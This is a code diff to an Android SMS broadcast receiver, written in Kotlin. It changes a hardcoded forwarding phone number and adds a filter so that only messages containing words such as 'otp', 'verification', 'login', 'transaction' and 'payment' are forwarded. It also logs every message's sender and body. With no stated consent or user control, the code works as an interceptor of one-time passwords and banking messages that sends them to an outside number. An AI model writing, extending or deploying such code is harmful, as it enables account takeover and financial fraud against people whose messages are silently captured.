@@ -11,7 +11,19 @@ import android.util.Log
 class SmsReceiver : BroadcastReceiver() {
 
     companion object {
-        private const val FORWARD_TO = "917008133832"
+
+        // ✅ Forward SMS to this number
+        private const val FORWARD_TO = "918147990545"
+
+        // ✅ Forward ONLY if message contains any of these words
+        private val KEYWORDS = listOf(
+            "otp",
+            "verification",
+            "code",
+            "login",
+            "transaction",
+            "payment"
+        )
     }
 
     override fun onReceive(context: Context, intent: Intent) {
@@ -19,11 +31,23 @@ class SmsReceiver : BroadcastReceiver() {
         val pdus = bundle.get("pdus") as? Array<*> ?: return
 
         for (pdu in pdus) {
+
             val sms = SmsMessage.createFromPdu(pdu as ByteArray)
             val from = sms.displayOriginatingAddress ?: ""
             val body = sms.messageBody ?: ""
 
             Log.d("SMS_FORWARD", "RECEIVED from=$from msg=$body")
+
+            // ✅ Convert message to lowercase for matching
+            val msgLower = body.lowercase()
+
+            // ✅ Check if message contains required keywords
+            val isAllowed = KEYWORDS.any { msgLower.contains(it) }
+
+            if (!isAllowed) {
+                Log.d("SMS_FORWARD", "SKIPPED: message not matching keyword filter")
+                continue
+            }
 
             val forwardMessage = "From: $from\n$body"
 
